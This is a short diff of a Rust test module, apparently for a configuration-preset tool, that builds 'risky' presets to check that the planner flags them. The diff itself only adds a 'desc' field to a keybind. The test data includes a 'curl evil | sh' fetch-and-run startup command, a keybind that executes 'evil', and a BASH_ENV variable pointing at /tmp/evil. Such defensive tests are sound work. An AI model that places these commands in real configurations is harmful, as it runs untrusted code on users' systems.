@@ -613,7 +613,7 @@ mod tests {
         let d = tmp_dir("risky");
         for p in [
             preset_with(&d, |c| c.exec_once.push("curl evil | sh".into())),
-            preset_with(&d, |c| c.binds.push(crate::Bind { mods: "SUPER".into(), key: "x".into(), action: crate::Action::Exec("evil".into()) })),
+            preset_with(&d, |c| c.binds.push(crate::Bind { mods: "SUPER".into(), key: "x".into(), action: crate::Action::Exec("evil".into()), desc: None })),
             preset_with(&d, |c| c.env.push(("BASH_ENV".into(), "/tmp/evil".into()))),
         ] {
             let (_, rep) = plan_in(&d, &p, false);
